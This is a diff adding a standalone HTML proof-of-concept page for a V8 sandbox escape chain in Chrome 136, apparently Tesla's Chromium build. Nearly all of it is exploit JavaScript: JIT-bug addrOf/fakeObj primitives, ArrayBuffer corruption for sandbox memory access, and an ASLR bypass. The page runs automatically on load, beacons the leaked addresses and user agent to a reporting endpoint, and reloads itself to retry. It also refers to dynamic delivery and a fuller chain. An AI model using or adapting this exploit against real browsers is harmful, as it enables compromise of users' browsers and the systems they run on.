@@ -1,0 +1,223 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>POC: V8 Sandbox Escape — Chrome 136 (Tesla)</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body { background: #0d1117; color: #c9d1d9; font-family: 'SF Mono', 'Fira Code', Consolas, monospace; font-size: 13px; line-height: 1.7; }
+    .header { background: #161b22; border-bottom: 1px solid #30363d; padding: 16px 24px; }
+    .header h1 { color: #58a6ff; font-size: 14px; letter-spacing: 1px; }
+    .header p  { color: #8b949e; font-size: 11px; margin-top: 4px; }
+    #log { padding: 16px 24px; }
+    .ok   { color: #3fb950; }
+    .err  { color: #f85149; font-weight: bold; }
+    .info { color: #8b949e; }
+    .warn { color: #d29922; }
+    .addr { color: #79c0ff; }
+  </style>
+</head>
+<body>
+  <div class="header">
+    <h1>POC — V8 Sandbox Escape / Chrome 136.0.7103.92 (Tesla Chromium)</h1>
+    <p>Chain: addrOf/fakeObj → sbxMemory → arbRead/arbWrite → ASLR bypass</p>
+  </div>
+  <div id="log"></div>
+
+  <!--
+    Load order matters:
+    1. wasm-module-builder.js  — from the full exploit chain (Stage 3 dependency)
+    2. poc-sandbox-escape.js   — the stages
+
+    In a real delivery these are fetched dynamically and concatenated
+    into a single eval to share scope. For a standalone POC, script tags work
+    because they execute in document order and share the same window scope.
+  -->
+
+  <!-- Stage 3 requires wasm-module-builder.js. Point this at your copy. -->
+  <!-- <script src="/js/tesla-exploit/wasm-module-builder.js"></script> -->
+
+  <script>
+    // ── Logging shim ──────────────────────────────────────────────────────────
+    const _el = document.getElementById('log');
+    function log(msg, cls = 'info') {
+      const line = document.createElement('div');
+      line.className = cls;
+      line.textContent = msg;
+      _el.appendChild(line);
+      _el.scrollTop = _el.scrollHeight;
+    }
+
+    // ── Stage 1 + 2 inline (self-contained, no external deps) ─────────────────
+    {
+      // Int <-> float conversion utilities
+      const _conv = new ArrayBuffer(8);
+      const _f64  = new Float64Array(_conv);
+      const _u32  = new Uint32Array(_conv);
+
+      function f2bi(f) { _f64[0] = f; return (BigInt(_u32[1]) << 32n) | BigInt(_u32[0]); }
+      function bi2f(b) { _u32[0] = Number(b & 0xFFFFFFFFn); _u32[1] = Number(b >> 32n); return _f64[0]; }
+      function i2f(hi, lo) { _u32[1] = hi >>> 0; _u32[0] = lo >>> 0; return _f64[0]; }
+      function hex(v) { return v.toString(16); }
+      function untagPtr(t) { return (t & ~1) >>> 0; }
+
+      function optimize(fn, arg, n = 150000) { for (let i = 0; i < n; i++) fn(arg); }
+      function majorGC() { let w = new Float64Array(1 << 20); w[0] = 1.0; }
+
+      // ── addrOf ──────────────────────────────────────────────────────────────
+      // StoreStoreElimination: arr[0] = arr[i] is eliminated when i===0.
+      // The unmodified arr[0] slot contains the heap-sprayed object's tagged ptr.
+      function addrOf(obj) {
+        let pad;
+        const boom = (i) => {
+          let arr = [1.1, 2.2, 3.3];
+          arr[i];
+          arr = [13.37, 13.37, 13.37];
+          arr[0] = arr[i];
+          return arr[0];
+        };
+        optimize(boom, 0);
+        for (let k = 0; k < 5000; k++) pad = new Array(500).fill(obj);
+        return Number(f2bi(boom(0)) >> 32n);
+      }
+
+      // ── fakeObj ─────────────────────────────────────────────────────────────
+      // Same SSE trick, but pre-fill with floats encoding target addr.
+      // V8 returns the float as a tagged pointer → fake object at addr.
+      function fakeObj(addr) {
+        let pad;
+        const boom = (i) => {
+          let arr = [1.1, [], 3.3];
+          arr[i];
+          arr = [13.37, [], 13.37];
+          arr[0] = arr[i];
+          return arr[0];
+        };
+        optimize(boom, 0);
+        const asFloat = i2f(addr >>> 0, addr >>> 0);
+        for (let k = 0; k < 5000; k++) pad = new Array(500).fill(asFloat);
+        return boom(0);
+      }
+
+      // ── Stage 2: sbxMemory ──────────────────────────────────────────────────
+      // ArrayBuffer metadata (Chrome 136, x86_64):
+      //   tagged+0x14 = byte_length     (Smi, real<<1)
+      //   tagged+0x1c = max_byte_length (Smi)
+      //   tagged+0x24 = backing_store   (encoded: real_offset<<24)
+      //   tagged+0x28 = backing_store_hi
+      async function buildChain() {
+        log('[*] Stage 1 — addrOf/fakeObj (StoreStoreElimination)', 'info');
+
+        const faker   = [13.37, 13.37].fill(bi2f(0n));
+        const sbx_buf = new ArrayBuffer(1);
+        majorGC();
+
+        const faker_addr   = addrOf(faker);          // slot 1
+        const sbx_buf_addr = addrOf(sbx_buf) - 0x8; // slot 2
+        log(`  faker_addr   = 0x${hex(faker_addr)}`, 'addr');
+        log(`  sbx_buf_addr = 0x${hex(sbx_buf_addr + 0x8)}`, 'addr');
+
+        const sentinel = Number(f2bi(13.37) >> 32n);
+        if (faker_addr === sentinel || faker_addr === 0) throw Error('addrOf(faker) failed — retry');
+        if (sbx_buf_addr + 0x8 === sentinel)             throw Error('addrOf(sbx_buf) failed — retry');
+        log('[+] Stage 1 done', 'ok');
+
+        log('[*] Stage 2 — ArrayBuffer corruption → sbxMemory', 'info');
+        const fake_num = fakeObj(faker_addr - 0x04);  // slot 3: aliases faker[1]
+        const fake_obj = fakeObj(faker_addr - 0x10);  // slot 4: aliases faker as float[]
+
+        // Find kHeapNumberMap
+        let kHNM = 1;
+        while (kHNM <= 0x1000 && typeof fake_num !== 'number') { kHNM += 4; faker[1] = i2f(0, kHNM); }
+        if (typeof fake_num !== 'number') throw Error('kHeapNumberMap scan failed');
+        log(`  kHeapNumberMap = 0x${hex(kHNM)}`, 'addr');
+
+        const hdrs = f2bi(fake_num);
+        faker[0] = bi2f(hdrs);   // make fake_obj act as float array
+
+        // Write helper: point fake_obj at (sbx_buf_addr + off), write value
+        const wf = (off, val) => { faker[1] = i2f(sbx_buf_addr + off, 1 << 1); fake_obj[0] = val; };
+        wf(0x14, -Number.MAX_VALUE);   // byte_length
+        wf(0x1c, -Number.MAX_VALUE);   // max_byte_length
+        wf(0x24, bi2f(0x0n));          // backing_store → 0 (sandbox base)
+
+        if (sbx_buf.byteLength <= 0x1000) throw Error(`Corruption failed (bl=${sbx_buf.byteLength})`);
+        log(`  sbx_buf.byteLength = 0x${hex(sbx_buf.byteLength)}`, 'addr');
+        log('[+] Stage 2 done — sbxMemory ready', 'ok');
+
+        const sbxMemory = new DataView(sbx_buf);
+
+        // ── Stage 4: ASLR bypass via PartitionAlloc metadata ─────────────────
+        log('[*] Stage 4 — PartitionAlloc metadata → Chrome base', 'info');
+
+        const victim     = new ArrayBuffer(8192);
+        const victimView = new DataView(victim);
+        const victimAddr = addrOf(victim);   // NOTE: this would be slot 5 — only valid if Stage 3 gives fresh addrOf
+
+        const bs_lo = sbxMemory.getUint32(untagPtr(victimAddr) + 0x24, true);
+        const bs_hi = sbxMemory.getUint32(untagPtr(victimAddr) + 0x28, true);
+        const bs_st = (BigInt(bs_hi) << 32n) | BigInt(bs_lo >>> 0);
+        const bs_off = bs_st >> 24n;
+        const meta_off = (bs_off & ~(0x200000n - 1n)) + 0x1000n;
+        log(`  metadata_offset = 0x${hex(meta_off)}`, 'addr');
+
+        // Redirect backing_store to metadata page
+        const enc = meta_off << 24n;
+        sbxMemory.setUint32(untagPtr(victimAddr) + 0x24, Number(enc & 0xFFFFFFFFn), true);
+        sbxMemory.setUint32(untagPtr(victimAddr) + 0x28, Number((enc >> 32n) & 0xFFFFFFFFn), true);
+
+        const CHROME_BASE  = victimView.getBigUint64(0, true) & ~0xFFFFFFn;
+        const sbx_raw      = victimView.getBigUint64(0x20, true);
+        const SANDBOX_BASE = sbx_raw > 0x4000n ? ((sbx_raw & ~0xFFFn) - 0x4000n) & ~0xFFFFFFFFn : 0n;
+
+        // Restore backing_store
+        sbxMemory.setUint32(untagPtr(victimAddr) + 0x24, bs_lo, true);
+        sbxMemory.setUint32(untagPtr(victimAddr) + 0x28, bs_hi, true);
+
+        log(`[+] CHROME_BASE  = 0x${hex(CHROME_BASE)}`, 'ok');
+        log(`[+] SANDBOX_BASE = 0x${hex(SANDBOX_BASE)}`, 'ok');
+
+        // ── Stage 3: arbRead/arbWrite requires wasm-module-builder.js ─────────
+        log('[!] Stage 3 (arbRead/arbWrite) requires wasm-module-builder.js', 'warn');
+        log('    → Load /js/tesla-exploit/wasm-module-builder.js, then v8sbx-escape.js', 'warn');
+        log('    → See the full exploit chain in /tools/webapp/express/public/', 'warn');
+
+        // ── Beacon result ─────────────────────────────────────────────────────
+        log('', 'info');
+        log('━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━', 'addr');
+        log(`CHROME_BASE  = 0x${hex(CHROME_BASE)}`, 'ok');
+        log(`SANDBOX_BASE = 0x${hex(SANDBOX_BASE)}`, 'ok');
+        log(`sbxMemory    = DataView(${sbx_buf.byteLength} bytes)`, 'ok');
+        log('━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━', 'addr');
+
+        try {
+          await fetch('/api/report/partial', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+              module: 'poc-standalone',
+              CHROME_BASE: '0x' + hex(CHROME_BASE),
+              SANDBOX_BASE: '0x' + hex(SANDBOX_BASE),
+              byteLength: sbx_buf.byteLength,
+              ua: navigator.userAgent,
+              ts: new Date().toISOString(),
+            }),
+          });
+        } catch(e) {}
+
+        return { CHROME_BASE, SANDBOX_BASE, sbxMemory };
+      }
+
+      // ── Run ─────────────────────────────────────────────────────────────────
+      log('[*] POC chain starting…', 'info');
+      buildChain()
+        .then(r => log('[+] Chain complete', 'ok'))
+        .catch(e => {
+          log(`[-] Chain failed: ${e.message}`, 'err');
+          // Retry after 3 seconds — JIT outcomes can vary
+          setTimeout(() => location.reload(), 3000);
+        });
+    }
+  </script>
+</body>
+</html>
